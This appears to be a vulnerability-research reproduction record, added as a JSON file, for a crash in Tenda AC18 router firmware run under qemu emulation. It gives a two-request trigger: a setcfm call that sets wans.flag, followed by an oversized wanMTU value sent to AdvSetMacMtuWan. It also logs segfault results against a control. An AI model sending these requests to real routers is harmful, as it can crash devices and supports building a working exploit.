@@ -1,0 +1,89 @@
+{
+  "schema": "tenda-ac18-sub7343C-unhooked-repro/1",
+  "sequence": [
+    "POST /goform/setcfm body save=1&name0=wans.flag&value0=2",
+    "POST /goform/AdvSetMacMtuWan body wanMTU=<512 bytes>"
+  ],
+  "runs": [
+    {
+      "runtime": "chroot+qemu-arm",
+      "repeats": 3,
+      "results": [
+        {
+          "rep": 1,
+          "setcfm": {
+            "status": "no-crash",
+            "signal": ""
+          },
+          "AdvSetMacMtuWan": {
+            "status": "no-crash",
+            "signal": ""
+          }
+        },
+        {
+          "rep": 2,
+          "setcfm": {
+            "status": "no-crash",
+            "signal": ""
+          },
+          "AdvSetMacMtuWan": {
+            "status": "crash",
+            "signal": "SIGSEGV"
+          }
+        },
+        {
+          "rep": 3,
+          "setcfm": {
+            "status": "no-crash",
+            "signal": ""
+          },
+          "AdvSetMacMtuWan": {
+            "status": "crash",
+            "signal": "SIGSEGV"
+          }
+        }
+      ]
+    },
+    {
+      "runtime": "chroot+qemu-arm",
+      "repeats": 3,
+      "results": [
+        {
+          "rep": 1,
+          "setcfm": {
+            "status": "no-crash",
+            "signal": ""
+          },
+          "AdvSetMacMtuWan": {
+            "status": "no-crash",
+            "signal": ""
+          }
+        },
+        {
+          "rep": 2,
+          "setcfm": {
+            "status": "no-crash",
+            "signal": ""
+          },
+          "AdvSetMacMtuWan": {
+            "status": "no-crash",
+            "signal": ""
+          }
+        },
+        {
+          "rep": 3,
+          "setcfm": {
+            "status": "no-crash",
+            "signal": ""
+          },
+          "AdvSetMacMtuWan": {
+            "status": "no-crash",
+            "signal": ""
+          }
+        }
+      ]
+    }
+  ],
+  "result": "unhooked original httpd: wans.flag=2 -> 2/3 AdvSetMacMtuWan crash; wans.flag=0 control -> 0/3 crash.",
+  "note": "The hook-free trigger uses setcfm to set wans.flag before the request to the parent handler. Still needs manual root-cause confirmation and is not a CVE truth item."
+}
